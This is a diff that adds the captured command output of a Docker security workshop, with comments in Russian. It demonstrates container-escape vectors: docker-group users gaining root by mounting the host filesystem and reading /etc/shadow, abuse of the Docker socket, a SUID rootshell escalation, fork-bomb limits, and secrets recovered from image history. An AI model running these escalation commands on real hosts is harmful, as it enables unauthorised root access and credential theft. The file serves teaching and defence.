@@ -1,0 +1,88 @@
+Реальный вывод команд воркшопа, снятый через demos/capture.sh.
+Машина: WSL2 (Ubuntu 24.04), Docker 28.5.1, Trivy 0.69.0, ядро 6.6.87.2.
+Имена контейнеров в VECTOR 2 обобщены; хэши в /etc/shadow не приводятся.
+Опасные варианты (fork-бомба без лимитов, TCP 2375, userns-remap) — canned, см. RUNBOOK.
+
+########## SETUP: кто мы и в какой группе ##########
+$ whoami
+creed
+$ id
+uid=1000(creed) gid=1000(creed) groups=1000(creed),27(sudo),100(users),989(docker)
+$ groups
+creed sudo users docker            # ← в группе docker, но НЕ root. Этого достаточно.
+
+########## VECTOR 0: общее ядро + контейнер = root ##########
+$ uname -a                                  # хост
+Linux Zephyrus25 6.6.87.2-microsoft-standard-WSL2 #1 SMP ... x86_64 GNU/Linux
+$ docker run --rm alpine uname -a           # контейнер — ядро совпадает до байта
+Linux f6fac4564bbe 6.6.87.2-microsoft-standard-WSL2 #1 SMP ... x86_64 Linux
+$ docker run --rm alpine id                 # под кем бежит контейнер по умолчанию
+uid=0(root) gid=0(root) groups=0(root),1(bin),2(daemon),...,10(wheel),...
+# ⇒ контейнер = root (UID 0), а user namespace общий ⇒ это UID 0 ХОСТА.
+
+########## VECTOR 1: docker group = root ##########
+$ docker run --rm -v /tmp:/tmp alpine sh -c "echo 'HACKED by container' > /tmp/pwned.txt"
+$ ls -la /tmp/pwned.txt
+-rw-r--r-- 1 root root 20 Jul 24 17:48 /tmp/pwned.txt     # владелец root, хотя мы creed
+
+$ docker run --rm -v /:/host alpine chroot /host sh -c "head -3 /etc/shadow"
+root:*:20305:0:99999:7:::
+daemon:*:20305:0:99999:7:::
+bin:*:20305:0:99999:7:::
+# (на боевом хосте вместо '*' здесь были бы хэши паролей вида root:$6$....:...)
+
+########## VECTOR 2: docker socket = ключи от королевства ##########
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock docker:cli docker ps
+CONTAINER ID   IMAGE                    COMMAND                  STATUS          NAMES
+07419eb41501   docker:cli               "docker-entrypoint.s…"   Up 1 sec        our_attacker
+a1b2c3d4e5f6   demo-web:latest          "/entrypoint.sh"         Up 3 days       app-web-1
+d840c8c8db04   postgres:16-alpine       "docker-entrypoint.s…"   Up 3 days       app-db-1
+10aa3cdc3154   ci-runner:latest         "/runner"                Up 3 days       gitlab-runner
+# ⇒ изнутри контейнера видим ВСЕ контейнеры хоста — включая чужие БД и CI.
+
+$ docker run --rm -v /var/run/docker.sock:/var/run/docker.sock alpine \
+    sh -c "apk add -q curl && curl -s --unix-socket /var/run/docker.sock http://localhost/version"
+{"Platform":{"Name":"Docker Engine - Community"},"Components":[{"Name":"Engine",
+ "Version":"28.5.1","Details":{"ApiVersion":"1.51","Arch":"amd64", ...}}]}
+# ⇒ даже БЕЗ docker CLI: сокет — это HTTP API, хватает curl.
+
+########## VECTOR 3: SUID escalation ##########
+$ docker build -t suid-demo exercises/03-suid-escalation
+$ docker run --rm -v /tmp:/persist suid-demo
+[*] copying rootshell to shared volume (/persist)...
+[*] setting owner root:root + SUID bit...
+$ ls -la /tmp/rootshell
+-rwsr-xr-x 1 root root 16272 Jul 24 17:48 /tmp/rootshell      # 's' = SUID, владелец root
+$ /tmp/rootshell            # запускает creed (не root), а внутри:
+[*] real uid=1000  effective uid=0
+[*] after setuid(0): uid=0  euid=0
+# id
+uid=0(root) gid=0(root) groups=0(root),27(sudo),...,1000(creed)
+# whoami
+root                                                          # ← мы root на ХОСТЕ
+
+########## VECTOR 4: fork bomb — механизм --pids-limit ##########
+$ docker run --rm --pids-limit 30 alpine cat /sys/fs/cgroup/pids.max
+30                                        # cgroup жёстко режет число процессов
+$ docker run --rm            alpine cat /sys/fs/cgroup/pids.max
+23985                                     # без лимита — тянется из хостового пула
+$ cat /proc/sys/kernel/pid_max
+4194304                                   # ~4 млн PID — ОБЩИЙ пул на весь хост
+# fork-бомба с --pids-limit 30 --memory 64m: контейнер упёрся, хост не задет:
+$ uptime
+ 17:48  up 3 days,  load average: 0.92, 0.91, 0.93
+
+########## VECTOR 5: разведка образов ##########
+$ docker build -t leaky-app -f exercises/05-image-recon/Dockerfile.leaky exercises/05-image-recon
+$ docker history --no-trunc leaky-app | grep DB_PASSWORD
+echo "DB_PASSWORD=SuperSecret123!"          # ← секрет в истории образа ПЛЕЙНТЕКСТОМ
+$ docker run --rm leaky-app ls /credentials.txt
+ls: /credentials.txt: No such file or directory   # в финальной ФС файла «нет»...
+# ...но он навсегда в слое 1 (dive/tar достанут) и в истории (выше).
+
+$ trivy image --scanners secret leaky-app
+ leaky-app (alpine 3.19.9)   Secrets: -           # удалённый секрет Trivy НЕ находит
+# зато секрет, доживший до финального образа, Trivy ловит и указывает слой:
+$ trivy image --scanners secret secret-survives
+CRITICAL: GitHub (github-pat)
+ /app/.env:1  (added by 'RUN /bin/sh -c mkdir -p /app && printf "GITHUB_TOKEN=...')
